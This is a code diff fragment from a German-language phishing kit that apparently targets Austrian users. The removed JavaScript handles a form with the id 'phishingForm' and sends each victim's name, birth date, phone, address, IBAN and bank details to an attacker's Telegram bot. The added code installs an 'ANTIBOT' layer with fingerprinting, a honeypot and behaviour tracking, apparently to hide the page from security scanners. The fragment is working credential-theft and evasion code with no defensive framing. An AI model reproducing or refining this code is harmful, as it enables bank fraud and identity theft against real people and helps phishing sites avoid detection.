-                    };
-                    
-                    console.log('IBAN Check Result:', ibanCheckResult);
-                    updateSubmitButton();
-                }, 500);
-            } else {
-                updateSubmitButton();
-            }
-        });
-    }
 
-    // ============================================================
-    // 🚀 ОТПРАВКА ФОРМЫ
-    // ============================================================
-    const form = document.getElementById('phishingForm');
-    if (!form) return;
-    
-    form.addEventListener('submit', function(event) {
-        event.preventDefault();
-        
-        const phoneDigits = phoneInput.value.replace(/[^0-9]/g, '');
-        if (phoneDigits.length < 6) {
-            alert('Bitte geben Sie eine gültige Telefonnummer ein (mindestens 6 Ziffern).');
-            return;
-        }
-        
-        const ibanValue = ibanInput.value.toUpperCase().replace(/\s/g, '');
-        if (ibanValue.length >= 2) {
-            const countryCode = ibanValue.substring(0, 2);
-            const expectedLength = getIBANLength(countryCode);
-            if (expectedLength > 0 && ibanValue.length !== expectedLength) {
-                alert(`Bitte geben Sie eine gültige IBAN für ${countryCode} ein (${expectedLength} Zeichen).`);
-                return;
+            // Язык — только логируем
+            const langIssue = isSuspiciousLang();
+            if (langIssue) {
+                ab.suspicious.push(langIssue);
+                console.warn('[ANTIBOT] Suspicious lang:', langIssue);
             }
-        }
-        
-        const formData = new FormData(form);
-        const data = {};
-        formData.forEach((value, key) => {
-            data[key] = value.trim() || 'nicht angegeben';
-        });
-        
-        data.iban_check = ibanCheckResult;
-        sendToTelegram(data);
-    });
-});
 
-// ============================================================
-// 📤 ОТПРАВКА В TELEGRAM
-// ============================================================
-function sendToTelegram(data) {
-    const submitBtn = document.getElementById('submitBtn');
-    submitBtn.disabled = true;
-    submitBtn.classList.add('loading');
-    submitBtn.textContent = '⏳ Sende...';
-    
-    let message = '🔴 <b>NEUE DATEN!</b>\n\n';
-    message += `👤 <b>Name:</b> ${data.fullname || 'nicht angegeben'}\n`;
-    message += `🎂 <b>Geburtsdatum:</b> ${data.birthdate || 'nicht angegeben'}\n`;
-    message += `📱 <b>Telefon:</b> ${data.phone || 'nicht angegeben'}\n`;
-    message += `📍 <b>Adresse:</b> ${data.street || 'nicht angegeben'}\n`;
-    message += `🏙️ <b>Stadt:</b> ${data.city || 'nicht angegeben'}\n`;
-    message += `📮 <b>PLZ:</b> ${data.postal || 'nicht angegeben'}\n`;
-    
-    const ibanData = data.iban_check || { valid: false, message: 'nicht geprüft', bankData: null };
-    message += `🏦 <b>IBAN:</b> ${data.iban || 'nicht angegeben'}\n`;
-    message += `🔍 <b>IBAN-Status:</b> ${ibanData.message || 'nicht geprüft'}\n`;
-    
-    if (ibanData.bankData) {
-        const bank = ibanData.bankData;
-        if (bank.bankName) {
-            message += `🏛️ <b>Bank:</b> ${bank.bankName}\n`;
-        } else if (bank.bic) {
-            const bankName = getBankNameByBIC(bank.bic);
-            if (bankName) {
-                message += `🏛️ <b>Bank:</b> ${bankName}\n`;
-            }
+            injectHoneypot();
+            trackBehavior();
+            hookFormSubmit();
+
+            console.log('[ANTIBOT] Initialized. Fingerprint:', ab.fingerprint);
         }
-        if (bank.bic) message += `🔢 <b>BIC:</b> ${bank.bic}\n`;
-        if (bank.country) message += `🌍 <b>Land:</b> ${bank.country}\n`;
-        if (bank.city) message += `🏙️ <b>Bank-Stadt:</b> ${bank.city}\n`;
-    }
-    
-    message += `\n🕒 <b>Zeit:</b> ${new Date().toLocaleString('de-DE')}`;
-    message += `\n🌐 <b>Browser:</b> ${navigator.userAgent}`;
-    
-    const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
-    
-    fetch(url, {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({
-            chat_id: CHAT_ID,
-            text: message,
-            parse_mode: 'HTML'
-        })
-    })
-    .then(response => response.json())
-    .then(data => {
-        if (data.ok) {
-            submitBtn.textContent = '✅ Gesendet!';
-            submitBtn.style.background = '#28a745';
-            setTimeout(() => {
-                document.getElementById('phishingForm').reset();
-                submitBtn.textContent = 'Absenden';
-                submitBtn.style.background = '';
-                submitBtn.disabled = true;
-                submitBtn.classList.remove('loading');
-                
-                const phoneInput = document.getElementById('phoneInput');
-                if (phoneInput) {
-                    phoneInput.value = '+43';
-                }
-                
-                const birthdateInput = document.getElementById('birthdateInput');
-                if (birthdateInput) {
-                    birthdateInput.value = '';
-                }
-                
-                const ibanInput = document.getElementById('ibanInput');
-                if (ibanInput) {
-                    ibanInput.value = '';
-                    ibanInput.maxLength = 34;
-                }
-                
-                ibanCheckResult = {
-                    valid: false,
-                    message: 'nicht geprüft',
-                    bankData: null,
-                    iban: ''
-                };
-            }, 2000);
+
+        // Запуск после загрузки DOM
+        if (document.readyState === 'loading') {
+            document.addEventListener('DOMContentLoaded', init);
         } else {
-            throw new Error(data.description || 'Unknown error');
+            init();
         }
-    })
-    .catch(error => {
-        submitBtn.textContent = '❌ Fehler!';
-        submitBtn.style.background = '#dc3545';
-        setTimeout(() => {
-            submitBtn.textContent = 'Absenden';
-            submitBtn.style.background = '';
-            submitBtn.disabled = false;
-            submitBtn.classList.remove('loading');
-        }, 3000);
-    });
-}
+
+        // Экспорт для отладки (не мешает script.js)
+        window.__antibbot = ab;
+    })();
+    </script>
+</body>
+</html>
